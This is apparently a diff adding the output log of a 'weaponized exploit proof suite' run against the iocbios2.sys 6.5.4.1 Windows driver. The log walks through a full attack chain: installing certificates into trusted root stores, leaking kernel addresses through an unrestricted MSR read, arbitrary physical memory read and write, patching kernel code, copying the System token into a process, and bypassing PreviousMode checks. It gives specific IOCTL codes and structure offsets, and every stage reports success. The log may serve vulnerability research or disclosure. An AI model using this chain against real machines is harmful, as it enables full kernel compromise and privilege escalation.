@@ -1,0 +1,94 @@
+        1 file(s) copied.
+        1 file(s) copied.
+cert file X:\ioc\testcert.cer len=794
+AddEncodedCertificate(TrustedPublisher flags=20000) ok=1 err=2148081668
+AddEncodedCertificate(TrustedRoot flags=20000) ok=1 err=2148081668
+AddEncodedCertificate(TrustedPublisher flags=10000) ok=0 err=2147942405
+AddEncodedCertificate(TrustedRoot flags=10000) ok=0 err=2147942405
+CreateService(PhysHelper) svc=0000017D46AA3740 err=0
+StartService ok=1 err=0
+state=4 win32exit=0 svcexit=0
+        1 file(s) copied.
+cert file X:\ioc\testcert.cer len=794
+AddEncodedCertificate(TrustedPublisher flags=20000) ok=1 err=2148081668
+AddEncodedCertificate(TrustedRoot flags=20000) ok=1 err=2148081668
+AddEncodedCertificate(TrustedPublisher flags=10000) ok=0 err=2147942405
+AddEncodedCertificate(TrustedRoot flags=10000) ok=0 err=2147942405
+CreateService(PortHelper) svc=0000022223373420 err=0
+StartService ok=1 err=0
+state=4 win32exit=0 svcexit=0
+        1 file(s) copied.
+=== RUN ioc_exp.exe === 
+=== ioc_weaponize: weaponized exploit proof suite for iocbios2.sys 6.5.4.1 ===
+PID=1192
+CreateFile(\\.\iocbios2) failed err=2
+CreateService(iocbios2) svc=000001F5BC42DF30 err=0
+StartService(iocbios2) ok=1 err=0
+QueryServiceStatus state=4 win32exit=0
+PhysHelper handle=00000000000000E0, PortHelper handle=00000000000000DC
+
+=== 1. RECON: version, PCI slots, MSR oracle, HPET ===
+  version IOCTL 0x2004 = 0x06050104
+  0x244C slot0 (MCHBAR qword) = 0x0000000000000000
+  0x2420 MSR 0x1A0 = 0x0000000000040001
+  0x2420 MSR 0x1A0 second read = 0x0000000000040001
+  0x2460 HPET 0xFED00000 len=0x400 ret=0x400 nonzero=33 first16=01a28680809698000000000000000000
+  0x2488 CMOS[0x3f] orig=0x00 wrote=0x5a read=0x5a restored=0x00
+  [PASS] 0x2488 single-byte OUT to CMOS
+
+=== 2. MSR ORACLE via 0x2444 ===
+  LSTAR(0xC0000082)=0xfffff806599b0c80 CSTAR(0xC0000083)=0xfffff806599b07c0
+  GS_BASE(0xC0000101)=0xfffff80658f42000 KERNEL_GS_BASE(0xC0000102)=0x000000b8301fb000
+  [PASS] 0x2444 unrestricted RDMSR oracle (LSTAR/CSTAR/GS/KGS)
+  derived nt_base = 0xfffff80659602000
+
+=== 3. PHYSICAL R/W PLANE: MCHBAR rebase + 0x2450/0x2454 on System EPROCESS ===
+  original MCHBAR qword = 0x0000000000000000
+  selftest 0x2450 base=MCHBAR pa=0x5948 len=64 ok=1 err=0 ret=0x40 first=0000
+  selftest 0x2450 base=0x10000000 pa=0x10005948 ok=1 err=0 ret=0x40 first=9b15
+  selftest 0x2450 base=0x119d0000 pa=0x119d5948 ok=1 err=0 ret=0x40 first=0c0c
+  System EPROCESS PA=0x7e05d040 TokenRaw=0xffffd0874520604e
+  0x2450 read @System+0x4b8 = 0xffffd0874520604e (MATCH)
+  0x2454 write verified by 0x2450 and PhysHelper (0xffffd0874520604e)
+  MCHBAR restore PASS
+  [PASS] 0x2450/0x2454 arbitrary physical R/W via MCHBAR rebase
+
+=== 4. KERNEL TEXT PATCH: PhysHelper scan -> 0x2450/0x2454 gate patch/restore ===
+  KASLR nt_base from 0x2444 = 0xfffff80659602000
+  found SeSinglePrivilegeCheck signature at phys=0x12de4b30 (image phys base=0x12800000)
+  original gate bytes=488bc44889580857
+  after 0x2454 patch=b001c34889580857
+  restored gate bytes=488bc44889580857
+  [PASS] kernel text physical read/write: gate patch + restore
+
+=== 6. DATA-ONLY TOKEN ESCALATION via 0x2450/0x2454 ===
+  NtCreateToken(custom user SID, SeAudit+SeChangeNotify) status=0x0 tok=00000000000000E4
+  created custom-SID child (suspended) pid=1208
+  child EPROCESS PA=0x70cf3340 ImageFileName='ioc_exp.exe' token_raw=0xffffd08745c48afb
+  0x2450 child token read=0xffffd08745c48afb (MATCH)
+  child token written via 0x2454
+  0x2450 child token readback=0xffffd0874520604e (MATCH)
+  child EPROCESS.Token overwritten with System token 0xffffd0874520604e
+=== ioc_weaponize child check ===
+child-token-user=S-1-5-18
+  resumed child exit code=0 (expected 0 = child saw S-1-5-18)
+  [PASS] data-only token escalation via MCHBAR + 0x2450/0x2454
+
+=== 7. POOL SLACK LEAK via 0x2018 ===
+  0x2018 S=0x38 call 0 ret=0x38 oob_last8=0000301441ab03f8
+  0x2018 S=0x38 call 1 ret=0x38 oob_last8=0000301441ab03f8
+  0x2018 S=0x38 call 2 ret=0x38 oob_last8=0000000000000000
+  0x2018 S=0x38 call 3 ret=0x38 oob_last8=0000000000000000
+  [PASS] 0x2018 pool-slack leak probe executed
+
+=== 5. LIVE PreviousMode(+0x232)=0 GATE BYPASS ===
+  KPCR=0xfffff80658f42000 CurrentThread=0xffffbe0845a83080 EPROCESS=0xffffbe08459e1080 (PID=1192 my=1192) PreviousMode=0x01 PA=0x574ee2b2
+  SeAudit+SeSystemEnv disabled: 0x2420 ok=0 err=1314 (expect 0 / 1314)
+  wrote PreviousMode=0x00 (method=0x2454) PA=0x574ee2b2
+  privs disabled + PreviousMode=0: 0x2420 ok=1 err=0 value=0x0 (expect success)
+  restored PreviousMode=0x01 (write_ok=1)
+  [PASS] PreviousMode(+0x232)=0 live gate bypass
+
+Final MCHBAR restore: 0x0000000000000000
+
+=== RESULT: failures=0 ===
